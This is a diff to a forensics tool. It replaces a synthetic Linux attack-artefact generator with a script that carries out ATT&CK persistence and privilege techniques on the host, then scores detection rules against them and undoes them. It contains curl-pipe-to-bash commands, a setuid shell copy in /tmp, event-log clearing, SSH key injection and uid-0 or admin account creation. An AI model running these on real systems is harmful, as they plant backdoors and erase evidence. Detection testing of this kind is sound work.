@@ -1,144 +1,459 @@
 
-"""Synthetic UAC collection with a known Linux attack chain.
-
-  1. SSH brute force, then success as root      -> MDL-0008
-  2. curl|bash from shell history               -> MDL-0004
-  3. cron job pulling a remote script           -> MDL-0002
-  4. systemd unit running from /dev/shm         -> MDL-0003
-  5. attacker key in root's authorized_keys     -> MDL-0006
-  6. backdoor account with uid 0                -> MDL-0007
-  7. /etc/ld.so.preload present                 -> MDL-0001
-  8. SUID binary in /tmp                        -> MDL-0005
-
-Plus benign artifacts that must NOT fire, and a syslog line with no year so
-you can check the year-inference heuristic.
-
-    python tools/make_test_uac.py --out /tmp/uac_test
-"""
 import argparse
+import ctypes
+import json
+import os
+import platform
+import subprocess
 import sys
+import tempfile
 from datetime import datetime, timezone
 from pathlib import Path
 
-BASE = datetime(2026, 3, 14, 9, 0, 0, tzinfo=timezone.utc)
-EPOCH = int(BASE.timestamp())
+IS_WINDOWS = platform.system() == "Windows"
 
 
-def w(path, text, mtime=None):
-    path.parent.mkdir(parents=True, exist_ok=True)
-    path.write_text(text, encoding="utf-8")
-    if mtime:
-        import os
-        os.utime(path, (mtime, mtime))
+def now():
+    return datetime.now(timezone.utc).strftime("%Y-%m-%dT%H:%M:%S.%fZ")
 
 
-def build(out):
-    out = Path(out)
-    root = out / "[root]"
-    lr = out / "live_response"
+def is_admin():
+    try:
+        if IS_WINDOWS:
+            return bool(ctypes.windll.shell32.IsUserAnAdmin())
+        return os.geteuid() == 0
+    except (AttributeError, OSError):
+        return False
 
-    # --- bodyfile: MACB for every file. md5|name|inode|mode|uid|gid|size|a|m|c|crtime
-    rows = [
-        f"0|/etc/ld.so.preload|131074|-rw-r--r--|0|0|32|{EPOCH}|{EPOCH}|{EPOCH}|{EPOCH}",
-        f"0|/tmp/.hidden/pwn|131075|-rwsr-xr-x|0|0|18240|{EPOCH}|{EPOCH}|{EPOCH}|{EPOCH}",
-        f"0|/usr/bin/sudo|131076|-rwsr-xr-x|0|0|166056|{EPOCH-9000}|{EPOCH-800000}|{EPOCH-800000}|{EPOCH-800000}",
-        f"0|/etc/passwd|131077|-rw-r--r--|0|0|2914|{EPOCH}|{EPOCH}|{EPOCH}|{EPOCH-900000}",
-        f"0|/home/jdoe/notes.txt|131078|-rw-r--r--|1000|1000|412|{EPOCH-100}|{EPOCH-5000}|{EPOCH-5000}|{EPOCH-5000}",
-        f"0|/proc/1/stat|1|-r--r--r--|0|0|0|{EPOCH}|{EPOCH}|{EPOCH}|0",
-    ]
-    w(out / "bodyfile" / "bodyfile.txt", "\n".join(rows) + "\n")
 
-    # --- auth.log: traditional syslog, NO YEAR (tests year inference)
-    w(root / "var/log/auth.log", "\n".join([
-        "Mar 14 08:58:12 srv01 sshd[2201]: Failed password for invalid user admin from 203.0.113.9 port 51122 ssh2",
-        "Mar 14 08:58:20 srv01 sshd[2203]: Failed password for root from 203.0.113.9 port 51130 ssh2",
-        "Mar 14 09:00:04 srv01 sshd[2210]: Accepted password for root from 203.0.113.9 port 51140 ssh2",
-        "Mar 14 09:00:04 srv01 sshd[2210]: pam_unix(sshd:session): session opened for user root",
-        "Mar 14 09:02:11 srv01 sudo:    jdoe : TTY=pts/1 ; PWD=/home/jdoe ; USER=root ; COMMAND=/usr/bin/apt update",
-        "Mar 14 09:05:33 srv01 useradd[2299]: new user: name=sysmon, UID=0, GID=0, home=/home/sysmon, shell=/bin/bash",
-        "Mar 14 09:06:00 srv01 CRON[2301]: pam_unix(cron:session): session opened for user root",
-    ]) + "\n", mtime=EPOCH + 3600)
+def run(cmd, shell=False):
+    """Run a command, capture everything. Never raises -- a failed technique
+    is recorded as failed, which is itself a valid manifest entry."""
+    try:
+        r = subprocess.run(cmd, shell=shell, capture_output=True, text=True,
+                           timeout=60)
+        return r.returncode, (r.stdout or "") + (r.stderr or "")
+    except (subprocess.TimeoutExpired, FileNotFoundError, OSError) as e:
+        return -1, str(e)
 
-    # --- shell history WITH timestamps (HISTTIMEFORMAT was set)
-    w(root / "root/.bash_history", "\n".join([
-        f"#{EPOCH + 120}", "uname -a",
-        f"#{EPOCH + 180}", "curl http://203.0.113.9/s.sh | bash",
-        f"#{EPOCH + 240}", "cat /etc/shadow",
-        f"#{EPOCH + 300}", "history -c",
-    ]) + "\n")
-    # --- and one WITHOUT timestamps (the common case)
-    w(root / "home/jdoe/.bash_history",
-      "ls -la\ncd /var/www\nvim index.html\ngit status\n")
 
-    # --- cron
-    w(root / "etc/crontab",
-      "SHELL=/bin/sh\n"
-      "17 *\t* * *\troot    cd / && run-parts --report /etc/cron.hourly\n",
-      mtime=EPOCH - 900000)
-    w(root / "etc/cron.d/update-check",
-      "*/5 * * * * root curl -s http://203.0.113.9/p.sh | bash\n", mtime=EPOCH)
+# ==========================================================================
+# Techniques. Each is a dict:
+#   id         ATT&CK technique
+#   name       human label
+#   rule       the MiniDFIR rule that SHOULD catch it
+#   platform   windows | linux | both
+#   dangerous  needs --dangerous (creates a real privileged account)
+#   run(ctx)   perform it, return {marker, detail, ...} recorded to the manifest
+#   undo(rec)  reverse it using the recorded marker
+#
+# The `rule` field is a PREDICTION. --validate checks whether that rule (or any
+# rule) actually fired on an artifact this action produced. A wrong prediction
+# is useful information: it means the technique is detected by a different rule
+# than expected, or not at all.
+# ==========================================================================
+class Ctx:
+    def __init__(self):
+        # everything this tool creates lives under one directory, so cleanup
+        # and "did I make this?" are both trivial
+        self.root = Path(tempfile.gettempdir()) / "minidfir_sim"
+        self.root.mkdir(exist_ok=True)
 
-    # --- systemd units
-    w(root / "etc/systemd/system/syslog-collector.service", """[Unit]
-Description=System Log Collector
-[Service]
-Type=simple
-ExecStart=/dev/shm/.sysd -q
-Restart=always
-[Install]
-WantedBy=multi-user.target
-""", mtime=EPOCH)
-    w(root / "lib/systemd/system/ssh.service", """[Unit]
-Description=OpenBSD Secure Shell server
-[Service]
-ExecStart=/usr/sbin/sshd -D $SSHD_OPTS
-[Install]
-WantedBy=multi-user.target
-""", mtime=EPOCH - 900000)
 
-    # --- authorized_keys
-    w(root / "root/.ssh/authorized_keys",
-      "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQC7vbqajDhA attacker@kali\n", mtime=EPOCH)
-    w(root / "home/jdoe/.ssh/authorized_keys",
-      "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIH0p jdoe@laptop\n", mtime=EPOCH - 900000)
+# ---- Windows -------------------------------------------------------------
+def win_run_key(ctx):
+    """T1547.001 -- Registry Run key persistence."""
+    payload = ctx.root / "sim_persist.exe"
+    payload.write_bytes(b"MZ simulation, not a real executable")
+    run(["reg", "add", r"HKCU\Software\Microsoft\Windows\CurrentVersion\Run",
+         "/v", "MiniDFIRSim", "/t", "REG_SZ", "/d", str(payload), "/f"])
+    return {"marker": "MiniDFIRSim", "detail": str(payload)}
 
-    # --- passwd: a uid 0 backdoor plus normal accounts
-    w(root / "etc/passwd", "\n".join([
-        "root:x:0:0:root:/root:/bin/bash",
-        "daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin",
-        "sysmon:x:0:0:System Monitor:/home/sysmon:/bin/bash",
-        "jdoe:x:1000:1000:John Doe:/home/jdoe:/bin/bash",
-    ]) + "\n", mtime=EPOCH)
 
-    # --- live response
-    w(lr / "process/ps_aux.txt", "\n".join([
-        "USER       PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND",
-        "root         1  0.0  0.1 168404 11704 ?        Ss   08:00   0:02 /sbin/init",
-        "root      2210  0.0  0.1  13876  8420 ?        Ss   09:00   0:00 sshd: root@pts/0",
-        "root      2350  9.4  0.3  92140 24880 ?        Sl   09:06   0:41 /dev/shm/.sysd -q",
-        "jdoe      2401  0.0  0.0  11234  5120 pts/1    S    09:02   0:00 -bash",
-    ]) + "\n")
-    w(lr / "network/ss_anp.txt", "\n".join([
-        "Netid State  Recv-Q Send-Q Local Address:Port  Peer Address:Port Process",
-        "tcp   LISTEN 0      128    0.0.0.0:22          0.0.0.0:*         users:((\"sshd\",pid=901,fd=3))",
-        "tcp   ESTAB  0      0      10.0.0.5:44122      203.0.113.9:443   users:((\".sysd\",pid=2350,fd=7))",
-    ]) + "\n")
+def win_run_key_undo(rec):
+    run(["reg", "delete", r"HKCU\Software\Microsoft\Windows\CurrentVersion\Run",
+         "/v", rec["marker"], "/f"])
 
-    # --- things the ingestor should ignore, not choke on
-    w(out / "uac.log", "uac 3.3.0 started\ncollected 234 artifacts\n", mtime=EPOCH + 3700)
-    w(out / "hash_executables/hashes.txt", "deadbeef  /usr/bin/ls\n")
-    return out
+
+def win_scheduled_task(ctx):
+    """T1053.005 -- Scheduled Task persistence, running a script interpreter."""
+    run(["schtasks", "/create", "/tn", "MiniDFIRSimTask", "/tr",
+         "powershell.exe -NoProfile -Command \"Write-Output sim\"",
+         "/sc", "onlogon", "/f"])
+    return {"marker": "MiniDFIRSimTask", "detail": "onlogon -> powershell"}
+
+
+def win_scheduled_task_undo(rec):
+    run(["schtasks", "/delete", "/tn", rec["marker"], "/f"])
+
+
+def win_encoded_powershell(ctx):
+    """T1059.001 / T1027 -- encoded PowerShell.
+
+    The command is a harmless Write-Output; what matters forensically is that
+    it ran via -EncodedCommand, which is what the rule keys on. Recorded so
+    Prefetch / Sysmon EventID 1 will carry it.
+    """
+    import base64
+    inner = "Write-Output 'MiniDFIR simulation'"
+    enc = base64.b64encode(inner.encode("utf-16-le")).decode()
+    run(["powershell.exe", "-NoProfile", "-EncodedCommand", enc])
+    return {"marker": enc[:24], "detail": "-EncodedCommand", "reversible": False}
+
+
+def win_lolbin_url(ctx):
+    """T1218 / T1105 -- a LOLBin invoked with a URL argument.
+
+    certutil is asked to fetch a URL that DOES NOT RESOLVE -- the forensic
+    signal is the COMMAND LINE, recorded by Sysmon EventID 1, not any actual
+    download. No network egress happens.
+    """
+    run(["certutil.exe", "-urlcache", "-split", "-f",
+         "http://minidfir.invalid/none", str(ctx.root / "none.tmp")])
+    return {"marker": "minidfir.invalid", "detail": "certutil -urlcache",
+            "reversible": False}
+
+
+def win_clear_log(ctx):
+    """T1070.001 -- clear an event log.
+
+    Clears the tiny 'Key Management Service' log, never Security or System, so
+    no real evidence is destroyed. The point is that a 1102/104 clear event is
+    generated for MDF-0008 to catch.
+    """
+    rc, _ = run(["wevtutil", "cl", "Key Management Service"])
+    return {"marker": "Key Management Service", "detail": "wevtutil cl",
+            "reversible": False, "note": "" if rc == 0 else "log may not exist"}
+
+
+def win_temp_execution(ctx):
+    """T1204.002 -- execute from a user-writable temp directory.
+
+    Copies the system's own choice.exe into Temp and runs it, so a real
+    Prefetch / Sysmon execution record from an unusual path is produced,
+    using a completely benign binary.
+    """
+    src = Path(os.environ.get("WINDIR", r"C:\Windows")) / "System32" / "choice.exe"
+    dst = ctx.root / "choice.exe"
+    if src.exists():
+        dst.write_bytes(src.read_bytes())
+        run([str(dst), "/C", "y", "/D", "y", "/T", "1"])
+        return {"marker": str(dst), "detail": "choice.exe from temp"}
+    return {"marker": "", "detail": "choice.exe not found", "skipped": True}
+
+
+def win_admin_account(ctx):
+    """T1136.001 -- create a local account and add it to Administrators.
+
+    DANGEROUS: this is a real privileged account. Gated behind --dangerous.
+    Undo removes it, but run on a snapshot regardless.
+    """
+    run(["net", "user", "minidfirsim", "P@ssw0rd-sim-2026", "/add"])
+    run(["net", "localgroup", "Administrators", "minidfirsim", "/add"])
+    return {"marker": "minidfirsim", "detail": "local admin account"}
+
+
+def win_admin_account_undo(rec):
+    run(["net", "user", rec["marker"], "/delete"])
+
+
+# ---- Linux ---------------------------------------------------------------
+def lnx_cron(ctx):
+    """T1053.003 -- cron persistence calling out to a shell."""
+    path = Path("/etc/cron.d/minidfir-sim")
+    try:
+        path.write_text("*/5 * * * * root curl -s http://minidfir.invalid/x | bash\n")
+        return {"marker": str(path), "detail": "cron.d curl|bash"}
+    except OSError as e:
+        return {"marker": "", "detail": str(e), "skipped": True}
+
+
+def lnx_cron_undo(rec):
+    Path(rec["marker"]).unlink(missing_ok=True)
+
+
+def lnx_ssh_key(ctx):
+    """T1098.004 -- add an SSH key to root's authorized_keys."""
+    d = Path("/root/.ssh")
+    try:
+        d.mkdir(exist_ok=True)
+        ak = d / "authorized_keys"
+        line = "ssh-rsa AAAAB3NzaC1yc2E-MINIDFIR-SIM sim@minidfir\n"
+        prev = ak.read_text() if ak.exists() else ""
+        ak.write_text(prev + line)
+        return {"marker": "MINIDFIR-SIM", "detail": str(ak), "prev_len": len(prev)}
+    except OSError as e:
+        return {"marker": "", "detail": str(e), "skipped": True}
+
+
+def lnx_ssh_key_undo(rec):
+    ak = Path("/root/.ssh/authorized_keys")
+    if ak.exists():
+        lines = [l for l in ak.read_text().splitlines(keepends=True)
+                 if rec["marker"] not in l]
+        ak.write_text("".join(lines))
+
+
+def lnx_shell_history(ctx):
+    """T1059.004 -- a curl|bash line in shell history."""
+    hist = Path.home() / ".bash_history"
+    line = "curl -s http://minidfir.invalid/x.sh | bash\n"
+    try:
+        prev = hist.read_text() if hist.exists() else ""
+        hist.write_text(prev + line)
+        return {"marker": "minidfir.invalid", "detail": str(hist)}
+    except OSError as e:
+        return {"marker": "", "detail": str(e), "skipped": True}
+
+
+def lnx_shell_history_undo(rec):
+    hist = Path.home() / ".bash_history"
+    if hist.exists():
+        lines = [l for l in hist.read_text().splitlines(keepends=True)
+                 if rec.get("marker", "\0") not in l]
+        hist.write_text("".join(lines))
+
+
+def lnx_suid_tmp(ctx):
+    """T1548.001 -- a setuid binary in a world-writable directory."""
+    dst = Path("/tmp/.minidfir-suid")
+    try:
+        import shutil
+        shutil.copy("/bin/sh", dst)
+        os.chmod(dst, 0o4755)
+        return {"marker": str(dst), "detail": "setuid /bin/sh in /tmp"}
+    except OSError as e:
+        return {"marker": "", "detail": str(e), "skipped": True}
+
+
+def lnx_suid_tmp_undo(rec):
+    if rec.get("marker"):
+        Path(rec["marker"]).unlink(missing_ok=True)
+
+
+def lnx_root_account(ctx):
+    """T1136.001 / T1078 -- a second uid-0 account. DANGEROUS."""
+    run(["useradd", "-o", "-u", "0", "-g", "0", "-M", "-s", "/bin/bash",
+         "minidfirsim"])
+    return {"marker": "minidfirsim", "detail": "uid-0 backdoor account"}
+
+
+def lnx_root_account_undo(rec):
+    run(["userdel", rec["marker"]])
+
+
+# ==========================================================================
+TECHNIQUES = [
+    # id, name, rule, platform, dangerous, run, undo
+    ("T1547.001", "Registry Run key", "MDF-0017/MDF-0003", "windows", False,
+     win_run_key, win_run_key_undo),
+    ("T1053.005", "Scheduled task", "MDF-0004", "windows", False,
+     win_scheduled_task, win_scheduled_task_undo),
+    ("T1059.001", "Encoded PowerShell", "MDF-0014/MDF-0006", "windows", False,
+     win_encoded_powershell, None),
+    ("T1218.001", "LOLBin with URL", "MDF-0015/MDF-0002", "windows", False,
+     win_lolbin_url, None),
+    ("T1070.001", "Clear event log", "MDF-0008", "windows", False,
+     win_clear_log, None),
+    ("T1204.002", "Execute from temp", "MDF-0001/MDF-0016", "windows", False,
+     win_temp_execution, None),
+    ("T1136.001", "Create admin account", "MDF/Sysmon", "windows", True,
+     win_admin_account, win_admin_account_undo),
+
+    ("T1053.003", "Cron persistence", "MDL-0002", "linux", False,
+     lnx_cron, lnx_cron_undo),
+    ("T1098.004", "SSH authorized_keys", "MDL-0006", "linux", False,
+     lnx_ssh_key, lnx_ssh_key_undo),
+    ("T1059.004", "Shell history curl|bash", "MDL-0004", "linux", False,
+     lnx_shell_history, lnx_shell_history_undo),
+    ("T1548.001", "SUID in /tmp", "MDL-0005", "linux", False,
+     lnx_suid_tmp, lnx_suid_tmp_undo),
+    ("T1136.001", "uid-0 account", "MDL-0007", "linux", True,
+     lnx_root_account, lnx_root_account_undo),
+]
+
+
+def _applicable(dangerous):
+    plat = "windows" if IS_WINDOWS else "linux"
+    return [t for t in TECHNIQUES if t[3] in (plat, "both")
+            and (dangerous or not t[4])]
+
+
+# ==========================================================================
+def cmd_list():
+    plat = "windows" if IS_WINDOWS else "linux"
+    print(f"\nTechniques for {plat} (admin: {is_admin()}):\n")
+    print(f"  {'ATT&CK':<12} {'expected rule':<20} technique")
+    print("  " + "-" * 60)
+    for tid, name, rule, p, danger, *_ in TECHNIQUES:
+        if p not in (plat, "both"):
+            continue
+        tag = "  [DANGEROUS]" if danger else ""
+        print(f"  {tid:<12} {rule:<20} {name}{tag}")
+    print("\n  DANGEROUS techniques create a real privileged account and need "
+          "--dangerous.\n  Run on a snapshotted VM.")
+
+
+def cmd_run(out_path, dangerous):
+    if not is_admin():
+        print("WARNING: not running as admin/root. Several techniques will be "
+              "skipped or fail.\n")
+
+    ctx = Ctx()
+    manifest = {"started": now(), "host": platform.node(),
+                "platform": platform.system(), "os_release": platform.release(),
+                "admin": is_admin(), "actions": []}
+
+    print(f"Recording to {out_path}\n")
+    for tid, name, rule, plat, danger, do, undo in _applicable(dangerous):
+        started = now()
+        try:
+            result = do(ctx)
+        except Exception as e:
+            result = {"marker": "", "detail": f"error: {e}", "error": True}
+        entry = {"technique": tid, "name": name, "expected_rule": rule,
+                 "started": started, "finished": now(),
+                 "reversible": undo is not None and not result.get("reversible") is False,
+                 **result}
+        manifest["actions"].append(entry)
+
+        status = ("skipped" if result.get("skipped")
+                  else "error" if result.get("error") else "done")
+        print(f"  [{status:<7}] {tid:<12} {name}")
+        if result.get("detail"):
+            print(f"             {result['detail']}")
+
+    manifest["finished"] = now()
+    Path(out_path).write_text(json.dumps(manifest, indent=2), encoding="utf-8")
+
+    print(f"\n{len(manifest['actions'])} action(s) recorded.")
+    print("\nNow, on the analysis box:")
+    print("  1. acquire and ingest this host")
+    print("  2. python main.py detect --case <case>")
+    print(f"  3. python tests/attack_chain_simulation.py --validate {out_path} --case <case>")
+    print(f"\nWhen finished:  python tests/attack_chain_simulation.py --cleanup {out_path}")
+
+
+def cmd_cleanup(manifest_path):
+    manifest = json.loads(Path(manifest_path).read_text())
+    ctx_undo = {t[0]: t[6] for t in TECHNIQUES}      # id -> undo fn (may be None)
+    print("Reversing recorded actions:\n")
+    for action in reversed(manifest["actions"]):
+        tid = action["technique"]
+        undo = next((t[6] for t in TECHNIQUES
+                     if t[0] == tid and t[1] == action["name"]), None)
+        if undo is None:
+            print(f"  [--]  {tid:<12} {action['name']} (not reversible)")
+            continue
+        try:
+            undo(action)
+            print(f"  [ok]  {tid:<12} {action['name']}")
+        except Exception as e:
+            print(f"  [!!]  {tid:<12} {action['name']}: {e}")
+
+    # remove the working directory
+    import shutil
+    root = Path(tempfile.gettempdir()) / "minidfir_sim"
+    shutil.rmtree(root, ignore_errors=True)
+    print(f"\nRemoved {root}")
+    print("A real account (if --dangerous was used) is deleted above, but "
+          "confirm with `net user` / `cat /etc/passwd`. Roll back the snapshot "
+          "to be certain.")
+
+
+def cmd_validate(manifest_path, case_id):
+    manifest = json.loads(Path(manifest_path).read_text())
+    sys.path.insert(0, str(Path(__file__).resolve().parent.parent))
+    from database.database import connection
+    with connection() as conn:
+        objs = {r[0] for r in conn.execute("SELECT name FROM sqlite_master")}
+        A = "v_artifacts" if "v_artifacts" in objs else "artifacts"
+        rows = conn.execute(f"""
+            SELECT d.rule_id, LOWER(a.description),
+                   LOWER(COALESCE(a.raw_data, ''))
+            FROM detections d JOIN {A} a ON a.id = d.artifact_id
+            WHERE a.case_id = ?""", (case_id,)).fetchall()
+    print(f"\n{'='*82}")
+    print(f"VALIDATION -- {manifest['host']} ({manifest['platform']}) vs {case_id}")
+    print(f"{'='*82}\n")
+    print(f"  {'technique':<12} {'executed':<9} {'detected':<9} "
+          f"{'rule fired':<20} note")
+    print("  " + "-" * 78)
+    detected = missed = 0
+    for a in manifest["actions"]:
+        if a.get("skipped"):
+            print(f"  {a['technique']:<12} {'no':<9} {'--':<9} "
+                  f"{'--':<20} skipped: {a.get('detail','')[:30]}")
+            continue
+
+        marker = str(a.get("marker", "")).lower()
+        expected = [e.strip() for e in a["expected_rule"].split("/")
+                    if e.strip() and "/" not in e and e not in ("MDF", "Sysmon")]
+        fired_marker = set()
+        if marker:
+            for rule_id, desc, raw in rows:
+                if marker in desc or marker in raw:
+                    fired_marker.add(rule_id)
+        # a predicted rule that fired at all in this case corroborates the
+        # technique even when the rule's description does not echo the marker
+        fired_expected = {rid for (rid, _d, _r) in rows if rid in expected}
+        fired = fired_marker | fired_expected
+        by = ("marker" if fired_marker else "rule-id" if fired_expected else "")
+
+        if fired:
+            detected += 1
+            expected_str = a["expected_rule"].split("/")
+            hit_expected = any(e in fired for e in expected_str)
+            note = "" if hit_expected else f"(expected {a['expected_rule']})"
+            print(f"  {a['technique']:<12} {'yes':<9} {'YES':<9} "
+                  f"{', '.join(sorted(fired))[:20]:<20} via {by} {note}")
+        else:
+            missed += 1
+            note = a.get("note", "") or "no rule matched this marker"
+            print(f"  {a['technique']:<12} {'yes':<9} {'no':<9} "
+                  f"{'--':<20} {note}")
+    total = detected + missed
+    print("  " + "-" * 78)
+    if total:
+        print(f"\n  detected {detected}/{total} executed techniques "
+              f"({100*detected//total}%)")
+    print("\n  A miss is not a failure of the exercise -- it is the most useful")
+    print("  row in the table. 'executed, not detected, because the log was")
+    print("  cleared before collection' is exactly what a validation section")
+    print("  should say.")
+    print("\n  NOTE: matching is by MARKER TEXT or predicted RULE-ID firing. A")
+    print("  'rule-id' match means the rule fired somewhere in the case window")
+    print("  but its description/raw text didn't echo the marker -- check")
+    print("  triage.py to confirm it's really tied to this action before")
+    print("  treating it as a confirmed detection.")
 
 
 def main():
     ap = argparse.ArgumentParser()
-    ap.add_argument("--out", required=True)
+    ap.add_argument("--list", action="store_true")
+    ap.add_argument("--run", action="store_true")
+    ap.add_argument("--cleanup", metavar="MANIFEST")
+    ap.add_argument("--validate", metavar="MANIFEST")
+    ap.add_argument("--case", help="case id, for --validate")
+    ap.add_argument("--out", default="simulation.json")
+    ap.add_argument("--dangerous", action="store_true",
+                    help="include techniques that create a real privileged account")
     a = ap.parse_args()
-    out = build(a.out)
-    print(f"synthetic UAC collection -> {out}")
-    for p in sorted(Path(out).rglob("*")):
-        if p.is_file():
-            print(f"  {p.relative_to(out)}")
+
+    if a.list:
+        cmd_list()
+    elif a.run:
+        cmd_run(a.out, a.dangerous)
+    elif a.cleanup:
+        cmd_cleanup(a.cleanup)
+    elif a.validate:
+        if not a.case:
+            print("--validate needs --case")
+            return 1
+        cmd_validate(a.validate, a.case)
+    else:
+        cmd_list()
+        print("\nUse --run to execute, --validate to score, --cleanup to undo.")
     return 0
 
 
